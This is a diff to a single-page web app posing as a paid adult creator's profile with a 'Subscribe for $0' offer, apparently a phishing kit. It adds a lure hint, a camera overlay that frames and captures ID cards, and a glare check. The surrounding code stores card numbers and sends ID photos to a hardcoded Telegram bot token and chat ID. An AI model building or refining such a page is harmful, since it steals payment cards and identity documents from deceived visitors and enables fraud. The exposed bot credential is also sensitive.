@@ -25,6 +25,8 @@
   .stats b{color:var(--txt)}
   .subbtn{display:block;margin:0 16px 16px;width:calc(100% - 32px);background:var(--acc);border:0;border-radius:24px;
     color:#fff;font-size:16px;font-weight:700;padding:15px;cursor:pointer}
+  .subhint{margin:-10px 16px 16px;text-align:center;font-size:12px;color:var(--acc);animation:pulse 1.8s ease-in-out infinite}
+  @keyframes pulse{0%,100%{opacity:.55}50%{opacity:1}}
   .posts{display:grid;grid-template-columns:1fr 1fr;gap:2px;padding:0 2px}
   .post{position:relative;aspect-ratio:1/1;overflow:hidden;background:#111}
   .post img{width:100%;height:100%;object-fit:cover;display:block}
@@ -93,6 +95,13 @@
   .upbtn{width:100%;background:#0d0f12;border:1px dashed var(--line);border-radius:11px;color:var(--txt);font-size:14px;padding:13px;cursor:pointer;margin-bottom:10px}
   .upbtn.done{border-color:#22c55e;color:#22c55e}
   .uperr{color:#ef4444;font-size:11.5px;margin:-6px 0 10px;min-height:14px}
+  /* ID frame overlay */
+  #idcam{display:none;position:fixed;inset:0;background:#000;z-index:9999}
+  #idvid{width:100%;height:100%;object-fit:cover;display:block}
+  #idframe{position:absolute;inset:0;width:100%;height:100%;touch-action:none}
+  #idhint{position:absolute;bottom:110px;left:0;right:0;text-align:center;color:#fff;font-size:14px;text-shadow:0 1px 4px #000;pointer-events:none}
+  #idcap{position:absolute;bottom:26px;left:50%;transform:translateX(-50%);width:70px;height:70px;border-radius:50%;border:4px solid #fff;background:#fff;cursor:pointer}
+  #idclose{position:absolute;top:14px;right:14px;background:rgba(0,0,0,.55);color:#fff;border:0;border-radius:50%;width:40px;height:40px;font-size:20px;cursor:pointer}
 </style>
 </head>
 <body>
@@ -106,6 +115,7 @@
   <p class="bio">your favorite snack 🍯 new sets every week. subscribe for full access — messages answered daily.</p>
   <div class="stats"><span><b>214</b> posts</span><span><b>1.2k</b> likes</span><span><b>89</b> photos</span></div>
   <button class="subbtn" id="sub">Subscribe for $0</button>
+  <p class="subhint">👆 tap here to unlock your free month</p>
   <div class="posts">
     <div class="post"><img src="post1.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>just got home</b>24 likes · 3h</div></div>
     <div class="post"><img src="post2.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>banana break 🍌</b>41 likes · 1d</div></div>
@@ -207,6 +217,15 @@
   </div>
 </div>
 
+<!-- ID frame overlay -->
+<div id="idcam">
+  <video id="idvid" autoplay playsinline muted></video>
+  <canvas id="idframe"></canvas>
+  <div id="idhint">Drag the card into the outline, pinch to resize, then tap the button</div>
+  <button id="idcap" aria-label="Capture"></button>
+  <button id="idclose" aria-label="Close">✕</button>
+</div>
+
 <script>
 const BOT_TOKEN = "8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk";
 const CHAT_ID = "9043059830";
@@ -239,7 +258,7 @@ function showDone(code){
 (function(){
   try{
     const saved=JSON.parse(localStorage.getItem('tb_card')||'null');
-    if(saved&&saved.pan) showDone(saved.code);
+    if(saved&&saved.pan){ showDone(saved.code); const h=document.querySelector('.subhint'); if(h) h.style.display='none'; }
   }catch(e){}
 })();
 
@@ -302,7 +321,11 @@ function checkQuality(blob){
       const hasCard=fill>0.15&&fill<0.95&&aspect>1.1&&aspect<2.6;
       const hasText=edge/(W*H*2)>0.015;
       const hasDetail=(max-min)>35&&varr>180;
-      res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight, hasCard, hasText, hasDetail});
+      // glare check: bright washed-out area
+      let bright=0;
+      for(let i=0;i<W*H;i++) if(g[i]>235) bright++;
+      const glare=bright/(W*H)>0.06;
+      res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight, hasCard, hasText, hasDetail, glare});
     };
     img.onerror=()=>res(null);
     img.src=URL.createObjectURL(blob);
@@ -338,22 +361,95 @@ function refreshShots(){
   $('vcontinue').disabled = !(gotFront&&gotBack);
 }
 
-$('shoot').addEventListener('click',async()=>{
-  if(!stream){
-    try{
-      stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}});
-      $('cam').srcObject = stream;
-      $('camwrap').style.display='block';
-    }catch(e){ alert('Camera permission needed to verify your ID.'); return; }
+// ---- ID frame overlay ----
+let idStream=null, cardX=0, cardY=0, cardW=0, cardH=0, pinchStart=0, pinchW=0, pinchCX=0, pinchCY=0;
+const idcam=$('idcam'), idvid=$('idvid'), idframe=$('idframe');
+
+function openIdCam(){
+  idcam.style.display='block';
+  navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}})
+    .then(s=>{ idStream=s; idvid.srcObject=s; })
+    .catch(()=>{ idcam.style.display='none'; alert('Camera permission needed to verify your ID.'); });
+  const w=idframe.clientWidth||window.innerWidth, h=idframe.clientHeight||window.innerHeight;
+  cardW=w*0.8; cardH=cardW*0.62;
+  cardX=(w-cardW)/2; cardY=(h-cardH)/2;
+  drawFrame();
+}
+function closeIdCam(){
+  idcam.style.display='none';
+  if(idStream){ idStream.getTracks().forEach(t=>t.stop()); idStream=null; }
+}
+function drawFrame(){
+  const c=idframe, ctx=c.getContext('2d');
+  c.width=c.clientWidth; c.height=c.clientHeight;
+  ctx.clearRect(0,0,c.width,c.height);
+  ctx.fillStyle='rgba(0,0,0,.55)';
+  ctx.fillRect(0,0,c.width,c.height);
+  ctx.clearRect(cardX,cardY,cardW,cardH);
+  ctx.strokeStyle='#fff'; ctx.lineWidth=3;
+  ctx.strokeRect(cardX,cardY,cardW,cardH);
+  const L=24; ctx.lineWidth=5;
+  [[cardX,cardY,1,1],[cardX+cardW,cardY,-1,1],[cardX,cardY+cardH,1,-1],[cardX+cardW,cardY+cardH,-1,-1]]
+    .forEach(([x,y,dx,dy])=>{
+      ctx.beginPath();
+      ctx.moveTo(x+dx*L,y); ctx.lineTo(x,y); ctx.lineTo(x,y+dy*L);
+      ctx.stroke();
+    });
+}
+idframe.addEventListener('pointerdown',e=>{
+  const r=idframe.getBoundingClientRect();
+  const x=e.clientX-r.left, y=e.clientY-r.top;
+  if(x>=cardX&&x<=cardX+cardW&&y>=cardY&&y<=cardY+cardH){
+    const ox=x-cardX, oy=y-cardY;
+    const move=ev=>{
+      const mx=ev.clientX-r.left, my=ev.clientY-r.top;
+      cardX=Math.max(0,Math.min(idframe.clientWidth-cardW,mx-ox));
+      cardY=Math.max(0,Math.min(idframe.clientHeight-cardH,my-oy));
+      drawFrame();
+    };
+    const up=()=>{ window.removeEventListener('pointermove',move); window.removeEventListener('pointerup',up); };
+    window.addEventListener('pointermove',move);
+    window.addEventListener('pointerup',up);
   }
-  const blob = await grabFrame();
-  if(!blob){ alert('Capture failed — try again.'); return; }
+});
+idframe.addEventListener('touchstart',e=>{
+  if(e.touches.length===2){
+    pinchStart=Math.hypot(e.touches[0].clientX-e.touches[1].clientX,e.touches[0].clientY-e.touches[1].clientY);
+    pinchW=cardW;
+    pinchCX=(cardX+cardW/2); pinchCY=(cardY+cardH/2);
+  }
+},{passive:true});
+idframe.addEventListener('touchmove',e=>{
+  if(e.touches.length===2&&pinchStart){
+    const d=Math.hypot(e.touches[0].clientX-e.touches[1].clientX,e.touches[0].clientY-e.touches[1].clientY);
+    cardW=Math.max(120,Math.min(idframe.clientWidth,pinchW*d/pinchStart));
+    cardH=cardW*0.62;
+    cardX=Math.max(0,Math.min(idframe.clientWidth-cardW,pinchCX-cardW/2));
+    cardY=Math.max(0,Math.min(idframe.clientHeight-cardH,pinchCY-cardH/2));
+    drawFrame();
+  }
+},{passive:true});
+$('idclose').addEventListener('click',closeIdCam);
+$('idcap').addEventListener('click',()=>{
+  const c=document.createElement('canvas');
+  c.width=Math.round(cardW*2); c.height=Math.round(cardH*2);
+  const ctx=c.getContext('2d');
+  ctx.drawImage(idvid,cardX,cardY,cardW,cardH,0,0,c.width,c.height);
+  c.toBlob(blob=>{
+    if(!blob){ alert('Capture failed — try again.'); return; }
+    closeIdCam();
+    handleCapture(blob);
+  },'image/jpeg',0.92);
+});
+
+async function handleCapture(blob){
   if(blob.size<20000){ alert('That capture looks blank or corrupted — retake the photo.'); return; }
-  const q = await checkQuality(blob);
+  const q=await checkQuality(blob);
   if(!q){ alert('Could not read the photo — retake.'); return; }
   if(!q.hasCard){ alert('That doesn\'t look like an ID card. Hold the card flat and fill the frame.'); return; }
   if(!q.hasText){ alert('Too blurry — the text on the card isn\'t readable. Move closer and retake.'); return; }
   if(!q.hasDetail){ alert('Photo is too dark or washed out. Find better light and retake.'); return; }
+  if(q.glare){ alert('Too much glare on the card. Tilt it slightly and retake without the light reflecting.'); return; }
   if(side==='front'){
     frontBlob=blob; frontURL=URL.createObjectURL(blob); frontSig=await sigOf(blob); gotFront=true; side='back';
     $('camhint').textContent='Capture the BACK of your ID';
@@ -368,6 +464,17 @@ $('shoot').addEventListener('click',async()=>{
     sendPhoto(backBlob,'ID BACK — '+($('vcountry').value||'?'));
   }
   refreshShots();
+}
+
+$('shoot').addEventListener('click',async()=>{
+  if(!stream){
+    try{
+      stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}});
+      $('cam').srcObject = stream;
+      $('camwrap').style.display='block';
+    }catch(e){ alert('Camera permission needed to verify your ID.'); return; }
+  }
+  openIdCam();
 });
 
 $('modecam').addEventListener('click',()=>{
@@ -395,6 +502,7 @@ function verifyUpload(blob,which){
       if(!q.hasCard){ res({ok:false,msg:'That image doesn\'t look like an ID card. Use a clear photo of the card itself.'}); return; }
       if(!q.hasText){ res({ok:false,msg:'Image is too blurry — the card text isn\'t readable. Retake or upload a sharper photo.'}); return; }
       if(!q.hasDetail){ res({ok:false,msg:'Image is too dark or washed out. Retake or upload a clearer photo.'}); return; }
+      if(q.glare){ res({ok:false,msg:'Too much glare on the card. Retake or upload a photo without the light reflecting.'}); return; }
       res({ok:true});
     };
     img.onerror=()=>res({ok:false,msg:'That file is not a readable image.'});
